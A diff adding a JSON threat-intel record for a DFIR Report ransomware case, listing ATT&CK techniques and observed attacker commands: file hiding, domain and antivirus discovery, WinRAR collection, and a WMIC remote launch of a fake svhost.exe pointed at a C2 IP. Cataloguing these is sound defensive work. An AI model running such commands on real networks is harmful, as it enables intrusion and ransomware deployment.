@@ -1,0 +1,124 @@
+{
+ "id": "2025-03-31-dfir-report-fake-zoom-ends-in-blacksuit-ransomware",
+ "source": "dfir-report",
+ "sourceName": "The DFIR Report",
+ "title": "Fake Zoom Ends in BlackSuit Ransomware",
+ "url": "https://thedfirreport.com/2025/03/31/fake-zoom-ends-in-blacksuit-ransomware/",
+ "published": "2025-03-31",
+ "summary": "Key Takeaways Case Summary This case from May 2024 started with a malicious download from a website mimicking the teleconferencing application Zoom. When visiting the website and downloading a file that seems intended for installing Zoom, the user was, in fact, installing a malicious program created with Inno Setup. The malicious program was a d3f@ck […]",
+ "techniques": [
+  "T1134",
+  "T1560.001",
+  "T1486",
+  "T1102.001",
+  "T1069.002",
+  "T1482",
+  "T1189",
+  "T1567.002",
+  "T1564.001",
+  "T1105",
+  "T1490",
+  "T1570",
+  "T1087.001",
+  "T1069.001",
+  "T1003.001",
+  "T1204.002",
+  "T1127.001",
+  "T1135",
+  "T1059.001",
+  "T1572",
+  "T1547.001",
+  "T1218.010",
+  "T1021.001",
+  "T1018",
+  "T1518.001",
+  "T1569.002",
+  "T1021.002",
+  "T1082",
+  "T1033",
+  "T1071.001",
+  "T1059.003",
+  "T1047"
+ ],
+ "cves": [],
+ "queries": [],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "attrib +s +h /D \"C:\\Program Files\\Windows NT\\*.*\"",
+   "program": "attrib.exe",
+   "section": "Defense Evasion"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net group \"domain admins\" /domain",
+   "program": "net.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "nltest /dclist:<DOMAINNAME>.local",
+   "program": "nltest.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "WMIC /Node:localhost /Namespace:\\\\root\\SecurityCenter2 Path AntiVirusProduct Get displayName /Format:List",
+   "program": "wmic.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net user <PRIV_USER> /domain",
+   "program": "net.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net view //<IP1>/",
+   "program": "net.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net view \\\\<IP1>\\ Note:now with correct '\\'",
+   "program": "net.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "nltest /domain_trusts /all_trusts",
+   "program": "nltest.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net view \\\\<IP2>\\",
+   "program": "net.exe",
+   "section": "Discovery"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "\"C:\\Program Files\\WinRAR\\WinRAR.exe\" a -ep1 -scul -r0 -iext -imon1 -- . G:\\REDACTED",
+   "program": "winrar.exe",
+   "section": "Collection"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "%WINDIR%\\system32\\cmd.exe /C wmic /node:\"REDACTED\" process call create \"%WINDIR%\\Temp\\svhost.exe \"143.244.146.183\"\"",
+   "program": "cmd.exe",
+   "section": "Command and Control"
+  }
+ ]
+}
